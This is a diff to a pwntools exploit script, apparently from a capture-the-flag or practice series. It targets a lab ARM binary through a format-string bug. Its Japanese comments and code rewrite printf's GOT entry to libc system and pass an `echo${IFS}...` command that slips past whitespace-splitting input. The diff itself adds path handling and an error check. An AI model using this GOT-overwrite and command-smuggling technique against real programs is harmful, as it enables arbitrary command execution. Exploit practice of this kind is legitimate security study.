@@ -13,7 +13,7 @@
 - 書き換えた後、次の入力を `system` に渡す。`echo${IFS}PWNED_ARMHF_LV15` は空白を含まないので
   `scanf("%s")` で切れず、しかもシェルでは `echo PWNED_ARMHF_LV15` に展開される
 """
-from .common import *  # noqa: F401,F403
+from .common import *
 
 from . import marker as stage_marker
 
@@ -45,13 +45,17 @@ def build_payload(system_addr: int, got: int) -> bytes:
 def run() -> bool:
     from pwn import ELF
 
-    elf = ELF("./hello_armhf_fmt_lazy", checksec=False)
+    elf = ELF(binary("hello_armhf_fmt_lazy"), checksec=False)
     got = elf.got["printf"]
     libc = libc_elf()
     system_off = libc.symbols["system"]
 
     io = spawn("hello_armhf_fmt_lazy")
     base = libc_base(io.pid)
+    if base is None:
+        log.failure("libc のベースが maps から取れない")
+        io.close()
+        return False
     system = base + system_off
     log.info(f"libc base={base:#x} system={system:#x} printf@got={got:#x}")
 
